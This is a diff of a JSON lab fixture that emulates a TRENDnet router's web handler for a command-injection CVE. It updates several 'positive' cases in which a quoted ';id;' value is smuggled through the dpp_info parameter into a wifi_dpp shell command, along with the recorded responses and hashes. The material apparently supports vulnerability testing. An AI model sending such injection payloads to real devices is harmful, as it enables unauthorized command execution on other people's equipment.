@@ -8,7 +8,7 @@
   "<html><head><title>404 Not Found</title></head><body>404 Not Found</body></html>\n"
  ],
  "cve": "CVE-2026-155980",
- "entry_sha256": "89e6a77ed713bd92822d91290b97b6141f5f77584abf91c4484c0c49b5a5c5bc",
+ "entry_sha256": "8ca88556074099509e5fcf393a4613ba545240e91a597e5b895f686f2e9243a8",
  "firmware": "2.18B03",
  "generated_by": "lab/trendnet-155980/build-vhost.py",
  "handlers": {
@@ -132,54 +132,70 @@
    "variant": "ezmesh_dpp_info_query"
   },
   {
+   "command": "wifi_dpp --uri \";id;\"",
+   "command_stdout": "dpp-uri=;id;\n",
+   "dpp_info": "\";id;\"",
    "group": "positive",
    "method": "GET",
-   "request": "/json/ezmesh_connect.lua?dpp_info=%22%3Bid%3B",
-   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\",\"command_stdout\":\"ZHBwLXVyaT0iO2lkOwo=\",\"dpp_info\":\"\\\";id;\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
+   "request": "/json/ezmesh_connect.lua?dpp_info=%22%3Bid%3B%22",
+   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\\\"\",\"command_stdout\":\"ZHBwLXVyaT07aWQ7Cg==\",\"dpp_info\":\"\\\";id;\\\"\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
    "response_headers": {
     "Content-Type": "application/json; charset=utf-8",
     "Server": "TRENDBrowser/2.18B03"
    },
-   "response_sha256": "fce0b76d70d4bdcc27db40553a1f0516366e374dc9287b02978caffcf4b5826e",
+   "response_sha256": "125ec4eebc68e75de177e3f1994fee914aa59148ce8bbfcd6b50987c79a290dd",
+   "spelling": "quoted_id",
    "status": 200,
    "variant": "ezmesh_dpp_info_query"
   },
   {
+   "command": "wifi_dpp --uri \";id;\"",
+   "command_stdout": "dpp-uri=;id;\n",
+   "dpp_info": "\";id;\"",
    "group": "positive",
    "method": "POST",
-   "request": "/json/ezmesh_connect.lua?dpp_info=%22%3Bid%3B",
-   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\",\"command_stdout\":\"ZHBwLXVyaT0iO2lkOwo=\",\"dpp_info\":\"\\\";id;\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
+   "request": "/json/ezmesh_connect.lua?dpp_info=%22%3Bid%3B%22",
+   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\\\"\",\"command_stdout\":\"ZHBwLXVyaT07aWQ7Cg==\",\"dpp_info\":\"\\\";id;\\\"\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
    "response_headers": {
     "Content-Type": "application/json; charset=utf-8",
     "Server": "TRENDBrowser/2.18B03"
    },
-   "response_sha256": "fce0b76d70d4bdcc27db40553a1f0516366e374dc9287b02978caffcf4b5826e",
+   "response_sha256": "125ec4eebc68e75de177e3f1994fee914aa59148ce8bbfcd6b50987c79a290dd",
+   "spelling": "quoted_id",
    "status": 200,
    "variant": "ezmesh_dpp_info_query"
   },
   {
+   "command": "wifi_dpp --uri \";id;\"",
+   "command_stdout": "dpp-uri=;id;\n",
+   "dpp_info": "\";id;\"",
    "group": "positive",
    "method": "GET",
-   "request": "/www/json/ezmesh_connect.lua?dpp_info=%22%3Bid%3B",
-   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\",\"command_stdout\":\"ZHBwLXVyaT0iO2lkOwo=\",\"dpp_info\":\"\\\";id;\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
+   "request": "/www/json/ezmesh_connect.lua?dpp_info=%22%3Bid%3B%22",
+   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\\\"\",\"command_stdout\":\"ZHBwLXVyaT07aWQ7Cg==\",\"dpp_info\":\"\\\";id;\\\"\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
    "response_headers": {
     "Content-Type": "application/json; charset=utf-8",
     "Server": "TRENDBrowser/2.18B03"
    },
-   "response_sha256": "fce0b76d70d4bdcc27db40553a1f0516366e374dc9287b02978caffcf4b5826e",
+   "response_sha256": "125ec4eebc68e75de177e3f1994fee914aa59148ce8bbfcd6b50987c79a290dd",
+   "spelling": "quoted_id",
    "status": 200,
    "variant": "ezmesh_dpp_info_query"
   },
   {
+   "command": "wifi_dpp --uri \";id;\"",
+   "command_stdout": "dpp-uri=;id;\n",
+   "dpp_info": "\";id;\"",
    "group": "positive",
    "method": "POST",
-   "request": "/www/json/ezmesh_connect.lua?dpp_info=%22%3Bid%3B",
-   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\",\"command_stdout\":\"ZHBwLXVyaT0iO2lkOwo=\",\"dpp_info\":\"\\\";id;\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
+   "request": "/www/json/ezmesh_connect.lua?dpp_info=%22%3Bid%3B%22",
+   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\\\"\",\"command_stdout\":\"ZHBwLXVyaT07aWQ7Cg==\",\"dpp_info\":\"\\\";id;\\\"\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
    "response_headers": {
     "Content-Type": "application/json; charset=utf-8",
     "Server": "TRENDBrowser/2.18B03"
    },
-   "response_sha256": "fce0b76d70d4bdcc27db40553a1f0516366e374dc9287b02978caffcf4b5826e",
+   "response_sha256": "125ec4eebc68e75de177e3f1994fee914aa59148ce8bbfcd6b50987c79a290dd",
+   "spelling": "quoted_id",
    "status": 200,
    "variant": "ezmesh_dpp_info_query"
   },
@@ -700,16 +716,20 @@
    "variant": "ezmesh_dpp_info_body"
   },
   {
+   "command": "wifi_dpp --uri \";id;\"",
+   "command_stdout": "dpp-uri=;id;\n",
+   "dpp_info": "\";id;\"",
    "group": "positive",
    "method": "POST",
    "request": "/json/ezmesh_connect.lua",
-   "request_body": "dpp_info=%22%3Bid%3B",
-   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\",\"command_stdout\":\"ZHBwLXVyaT0iO2lkOwo=\",\"dpp_info\":\"\\\";id;\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
+   "request_body": "dpp_info=%22%3Bid%3B%22",
+   "response": "{\"command\":\"wifi_dpp --uri \\\";id;\\\"\",\"command_stdout\":\"ZHBwLXVyaT07aWQ7Cg==\",\"dpp_info\":\"\\\";id;\\\"\",\"handler\":\"ezmesh_connect.lua\",\"status\":\"success\"}\n",
    "response_headers": {
     "Content-Type": "application/json; charset=utf-8",
     "Server": "TRENDBrowser/2.18B03"
    },
-   "response_sha256": "fce0b76d70d4bdcc27db40553a1f0516366e374dc9287b02978caffcf4b5826e",
+   "response_sha256": "125ec4eebc68e75de177e3f1994fee914aa59148ce8bbfcd6b50987c79a290dd",
+   "spelling": "quoted_id",
    "status": 200,
    "variant": "ezmesh_dpp_info_body"
   },
@@ -931,5 +951,5 @@
    "{\"status\":\"ok\",\"mesh\":\"master\",\"nodes\":1}\n"
   ]
  },
- "store_sha256": "bb506662433b90c6405afa27f6bd378309da74ba092ea62a86a6c23ed7e08cf9"
+ "store_sha256": "762f66e23a3bb32105d487c5c6525b5b3759a30dde838118a6a512a5d0c76e9e"
 }
